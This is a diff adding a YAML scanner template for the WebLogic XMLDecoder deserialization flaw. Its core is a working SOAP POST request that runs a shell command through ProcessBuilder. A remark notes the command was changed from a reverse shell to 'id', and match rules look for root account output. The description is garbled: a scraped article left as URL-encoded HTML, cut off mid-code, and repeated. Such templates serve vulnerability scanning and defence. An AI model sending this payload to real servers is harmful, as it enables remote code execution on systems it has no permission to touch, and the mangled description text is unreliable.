@@ -1,0 +1,151 @@
+Id:
+VulnIde: 'vuln-Tss-6303'
+Name: 'WebLogic-XMLDecoder 反序列化漏洞分析'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/wls-wsat/CoordinatorPortType'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/86.0.4240.111 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+      Content-type: text/xml
+    PostData: |-
+      <soapenv:Envelope xmlns:soapenv="http://schemas.xmlsoap.org/soap/envelope/"> <soapenv:Header>
+      <work:WorkContext xmlns:work="http://bea.com/2004/06/soap/workarea/">
+      <java version="1.4.0" class="java.beans.XMLDecoder">
+      <void class="java.lang.ProcessBuilder">
+      <array class="java.lang.String" length="3">
+      <void index="0">
+      <string>/bin/sh</string>
+      </void>
+      <void index="1">
+      <string>-c</string>
+      </void>
+      <void index="2">
+      <string>id</string>
+      </void>
+      </array>
+      <void method="start"/></void>
+      </java>
+      </work:WorkContext>
+      </soapenv:Header>
+      <soapenv:Body/>
+      </soapenv:Envelope>
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头；原载荷为反弹 shell，按只读护栏改为 id 命令探测，命中规则同样取 uid 输出）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】WebLogic-XMLDecoder 反序列化漏洞分析
+  
+  【复现要点（语料节选）】
+  %3Cblockquote%3E
+  %3Cp%3E本文由 %3Ca href="http://ksria.com/simpread/"%3E简悦 SimpRead%3C/a%3E 转码， 原文地址 %3Ca href="https://mp.weixin.qq.com/s/WjsqEAH_iRuxgqoawDrTZQ"%3Emp.weixin.qq.com%3C/a%3E%3C/p%3E
+  %3C/blockquote%3E
+  %3Ch1%3E%3Cstrong%3EXMLEncoder&XMLDecoder%3C/strong%3E%3C/h1%3E
+  %3Cp%3EXMLDecoder/XMLEncoder 是在 JDK1.4 版中添加的 XML 格式序列化持久性方案，使用 XMLEncoder 来生成表示 JavaBeans 组件 (bean) 的 XML 文档，用 XMLDecoder 读取使用 XMLEncoder 创建的 XML 文档获取 JavaBeans。%3C/p%3E
+  %3Ch2%3EXMLEncoder%3C/h2%3E
+  %3Cp%3E例子代码如下%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Epackage ghtwf01.demo;
+  import javax.swing.*;
+  import java.beans.XMLEncoder;
+  import java.io.BufferedOutputStream;
+  import java.io.FileNotFoundException;
+  import java.io.FileOutputStream;
+  public class XmlEncoder {
+   public static void main(String[] args) throws FileNotFoundException {
+   XMLEncoder e = new XMLEncoder(new BufferedOutputStream(new FileOutputStream("result.xml")));
+   e.writeObject(new JButton("Hello,xml"));
+   e.close();
+   }
+  }
+  %3C/pre%3E
+  %3Cp%3E序列化了 JButton 类，得到的 XML 文档如下%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E<?xml version="1.0" encoding="UTF-8"?>
+  <java version="1.8.0_181" class="java.beans.XMLDecoder">
+   <object class="javax.swing.JButton">
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-12438）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=112438
+  https://mp.weixin.qq.com/s/WjsqEAH_iRuxgqoawDrTZQ
+  https://xz.aliyun.com/t/5046
+  https://xz.aliyun.com/t/5046%3C/a%3E%3C/p%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: WebLogic-XMLDecoder 反序列化漏洞分析
+    Description: |
+      【语料描述】WebLogic-XMLDecoder 反序列化漏洞分析
+      
+      【复现要点（语料节选）】
+      %3Cblockquote%3E
+      %3Cp%3E本文由 %3Ca href="http://ksria.com/simpread/"%3E简悦 SimpRead%3C/a%3E 转码， 原文地址 %3Ca href="https://mp.weixin.qq.com/s/WjsqEAH_iRuxgqoawDrTZQ"%3Emp.weixin.qq.com%3C/a%3E%3C/p%3E
+      %3C/blockquote%3E
+      %3Ch1%3E%3Cstrong%3EXMLEncoder&XMLDecoder%3C/strong%3E%3C/h1%3E
+      %3Cp%3EXMLDecoder/XMLEncoder 是在 JDK1.4 版中添加的 XML 格式序列化持久性方案，使用 XMLEncoder 来生成表示 JavaBeans 组件 (bean) 的 XML 文档，用 XMLDecoder 读取使用 XMLEncoder 创建的 XML 文档获取 JavaBeans。%3C/p%3E
+      %3Ch2%3EXMLEncoder%3C/h2%3E
+      %3Cp%3E例子代码如下%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Epackage ghtwf01.demo;
+      import javax.swing.*;
+      import java.beans.XMLEncoder;
+      import java.io.BufferedOutputStream;
+      import java.io.FileNotFoundException;
+      import java.io.FileOutputStream;
+      public class XmlEncoder {
+       public static void main(String[] args) throws FileNotFoundException {
+       XMLEncoder e = new XMLEncoder(new BufferedOutputStream(new FileOutputStream("result.xml")));
+       e.writeObject(new JButton("Hello,xml"));
+       e.close();
+       }
+      }
+      %3C/pre%3E
+      %3Cp%3E序列化了 JButton 类，得到的 XML 文档如下%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E<?xml version="1.0" encoding="UTF-8"?>
+      <java version="1.8.0_181" class="java.beans.XMLDecoder">
+       <object class="javax.swing.JButton">
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-12438）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-12438)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-12438). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
